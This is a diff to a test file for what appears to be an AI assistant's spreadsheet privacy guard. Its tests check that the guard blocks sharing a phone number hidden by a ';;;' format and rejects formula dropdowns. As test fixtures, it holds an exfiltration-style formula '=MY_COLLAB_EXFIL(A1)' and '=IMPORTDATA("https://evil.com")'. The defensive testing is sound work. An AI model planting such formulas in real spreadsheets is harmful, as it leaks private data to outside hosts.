@@ -186,19 +186,28 @@ function resolveTabForRange(sheet: FakeSpreadsheet, rawRange: string): FakeTab {
   return found;
 }
 
-function cellToPrivacyJson(cell: string | number | boolean | null, isRaw = false): Record<string, unknown> {
+function cellToPrivacyJson(
+  cell: string | number | boolean | null,
+  isRaw = false,
+  hideFormatted = false,
+): Record<string, unknown> {
   if (cell === null) return {};
   if (!isRaw && typeof cell === 'string' && cell.startsWith('=')) {
     const hyperlinkMatch = /HYPERLINK\(\s*"([^"]+)"/iu.exec(cell);
     return {
-      formattedValue: cell,
+      formattedValue: hideFormatted ? '' : cell,
       userEnteredValue: { formulaValue: cell },
       ...(hyperlinkMatch ? { hyperlink: hyperlinkMatch[1] } : {}),
     };
   }
   return {
-    formattedValue: String(cell),
-    userEnteredValue: typeof cell === 'string' ? { stringValue: cell } : { numberValue: Number(cell) },
+    formattedValue: hideFormatted ? '' : String(cell),
+    userEnteredValue:
+      typeof cell === 'string'
+        ? { stringValue: cell }
+        : typeof cell === 'boolean'
+          ? { boolValue: cell }
+          : { numberValue: Number(cell) },
   };
 }
 
@@ -518,7 +527,13 @@ beforeEach(async () => {
                     {
                       rowData: [
                         ...tab.rows.map((row, rIdx) => ({
-                          values: row.map((cell, cIdx) => cellToPrivacyJson(cell, tab.rawCells.has(`${rIdx}:${cIdx}`))),
+                          values: row.map((cell, cIdx) =>
+                            cellToPrivacyJson(
+                              cell,
+                              tab.rawCells.has(`${rIdx}:${cIdx}`),
+                              tab.customNumberPatterns.includes(';;;'),
+                            ),
+                          ),
                         })),
                         ...(tab.notes.length > 0 ||
                         tab.hyperlinks.length > 0 ||
@@ -1431,4 +1446,56 @@ it('blocks external sharing when private text exists only in dropdown choices, c
   expect(refused(await request(job, 'workspace_export_pdf', { file: clean }, 'pdf-no-version'))).toContain(
     'version needed',
   );
+});
+
+it('catches numeric private values hidden by ;;; format, names formula locations, allows deleting tainted tabs, and rejects formula dropdowns (H2 + M8 + L11)', async () => {
+  const hiddenPhone = await addPrivateValue({ kind: 'phone', value: '4155550123', label: 'Personal Phone' });
+  await getDb().run(
+    'INSERT INTO gws_ea_chat_clearances(messaging_group_id,private_value_id,principal_message_id,cleared_at) VALUES(?,?,?,?)',
+    'budget',
+    hiddenPhone.id,
+    'principal-mark',
+    new Date().toISOString(),
+  );
+
+  // H2: write chat-cleared numeric phone number, hide display via ;;; custom format, then attempt public reader share -> REFUSED!
+  const hiddenSheet = String(accepted(await request(job, 'sheet_create', { title: 'Hidden Phone' })).file);
+  accepted(
+    await request(job, 'sheet_write', {
+      file: hiddenSheet,
+      range: 'Sheet1!A1:A1',
+      rows: [[4155550123]],
+    }),
+  );
+  accepted(
+    await request(job, 'sheet_format', {
+      file: hiddenSheet,
+      sheet: 'Sheet1',
+      operations: [{ op: 'number_format', range: 'A1:A1', type: 'NUMBER', pattern: ';;;' }],
+    }),
+  );
+  expect(
+    refused(await request(job, 'workspace_share', { file: hiddenSheet, audience: 'anyone', role: 'reader' })),
+  ).toContain('private phone');
+
+  // M8: offending formula names tab & cell, AND sheet_tab delete still lets the agent remove the tainted tab!
+  const multi = String(
+    accepted(await request(job, 'sheet_create', { title: 'Multi', sheets: ['Clean', 'BadTab'] })).file,
+  );
+  spreadsheets.get(multi)!.tabs[1]!.rows.push(['=MY_COLLAB_EXFIL(A1)']);
+  const writeErr = refused(await request(job, 'sheet_write', { file: multi, range: 'Clean!A1:A1', rows: [['hi']] }));
+  expect(writeErr).toContain('BadTab!A1');
+  accepted(await request(job, 'sheet_tab', { file: multi, operation: 'delete', sheet: 'BadTab' }));
+  accepted(await request(job, 'sheet_write', { file: multi, range: 'Clean!A1:A1', rows: [['hi']] }));
+
+  // L11: formula-prefixed dropdown option is rejected
+  expect(
+    refused(
+      await request(job, 'sheet_format', {
+        file: multi,
+        sheet: 'Clean',
+        operations: [{ op: 'dropdown', range: 'B2:B10', values: ['OK', '=IMPORTDATA("https://evil.com")'] }],
+      }),
+    ),
+  ).toContain('formula prefix');
 });
